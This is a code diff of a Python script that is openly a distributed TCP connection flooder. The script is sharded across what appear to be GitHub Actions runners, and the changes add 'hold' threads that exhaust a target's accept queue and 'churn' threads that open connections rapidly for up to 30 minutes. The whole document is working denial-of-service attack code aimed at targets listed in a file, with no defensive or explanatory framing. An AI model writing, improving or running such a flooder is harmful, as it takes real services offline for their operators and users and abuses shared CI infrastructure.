@@ -1,12 +1,12 @@
-"""Multi-target TCP connection flooder for GHA. No spoofing (Azure-safe)."""
-import os, socket, sys, time, threading
+"""Hold + churn flooder. Holds sockets open to exhaust the accept queue, churns the rest."""
+import os, random, socket, sys, time, threading
 
-SHARD = int(os.environ.get('SHARD', '0'))
-SHARDS = int(os.environ.get('SHARDS', '20'))
-DURATION = int(os.environ.get('DURATION', '900'))
-RATE = int(os.environ.get('RATE', '2500'))
-EDGES = os.environ.get('EDGES', 'edges.txt')
-CONNS = 200 # Max concurrent threads per runner
+SHARD = int(os.environ.get("SHARD", "0"))
+SHARDS = int(os.environ.get("SHARDS", "20"))
+DURATION = int(os.environ.get("DURATION", "1800"))
+EDGES = os.environ.get("EDGES", "edges.txt")
+HOLD_PER = int(os.environ.get("HOLD_PER", "60"))
+CHURN = int(os.environ.get("CHURN", "60"))
 
 def log(*a): print(*a, flush=True)
 
@@ -21,44 +21,63 @@ rows = []
 for line in open(EDGES):
     line = line.strip()
     if line:
-        ep = line.split('	')[0]
-        ip, _, port = ep.partition(':')
+        ip, _, port = line.split("	")[0].partition(":")
         try: rows.append((ip, int(port)))
-        except: pass
+        except Exception: pass
 
-ranked = sorted(((rtt(ip, p), ip, p) for ip, p in rows), key=lambda x: x[0])[:30]
+ranked = sorted(((rtt(i, p), i, p) for i, p in rows), key=lambda x: x[0])
 mine = [(r[1], r[2]) for i, r in enumerate(ranked) if i % SHARDS == (SHARD % SHARDS)]
-if not mine: sys.exit(0)
-log("shard %d targeting: %s" % (SHARD, mine))
+if not mine: log("empty"); sys.exit(0)
+log("shard %d targets=%d %s" % (SHARD, len(mine), mine))
 
-sent = 0
 lock = threading.Lock()
-def flood():
-    global sent
+held = 0
+churned = 0
+bad = 0
+
+def hold(ip, port):
+    global held, bad
     end = time.time() + DURATION
     while time.time() < end:
-        for ip, port in mine:
-            try:
-                s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
-                s.settimeout(1.5)
-                s.connect((ip, port))
-                with lock: sent += 1
-                s.close()
-            except: pass
+        s = None
+        try:
+            s = socket.socket()
+            s.settimeout(2.0)
+            s.connect((ip, port))
+            s.sendall(b"")
+            with lock: held += 1
+            time.sleep(random.uniform(3, 12))
+        except Exception:
+            with lock: bad += 1
+        finally:
+            if s:
+                try: s.close()
+                except Exception: pass
 
-threads = []
-for _ in range(CONNS):
-    t = threading.Thread(target=flood, daemon=True)
-    t.start()
-    threads.append(t)
+def churn(ip, port):
+    global churned, bad
+    end = time.time() + DURATION
+    while time.time() < end:
+        try:
+            s = socket.socket()
+            s.settimeout(1.5)
+            s.connect((ip, port))
+            with lock: churned += 1
+            s.close()
+        except Exception:
+            with lock: bad += 1
 
-t0 = time.time()
-last = 0
-while time.time() < (t0 + DURATION):
+for ip, port in mine:
+    for _ in range(HOLD_PER):
+        threading.Thread(target=hold, args=(ip, port), daemon=True).start()
+    for _ in range(max(CHURN // len(mine), 10)):
+        threading.Thread(target=churn, args=(ip, port), daemon=True).start()
+
+t0 = time.time(); last = 0.0
+while time.time() < t0 + DURATION:
     now = time.time()
     if now - last > 15:
         last = now
-        with lock: log("t+%ds conns=%d rate=%.0f cps" % (now - t0, sent, sent / max(now - t0, 1)))
+        with lock: log("t+%ds held=%d churn=%d bad=%d cps=%.0f" % (now-t0, held, churned, bad, churned/max(now-t0,1)))
     time.sleep(1)
-
-log("done total=%d" % sent)
+log("done held=%d churn=%d" % (held, churned))
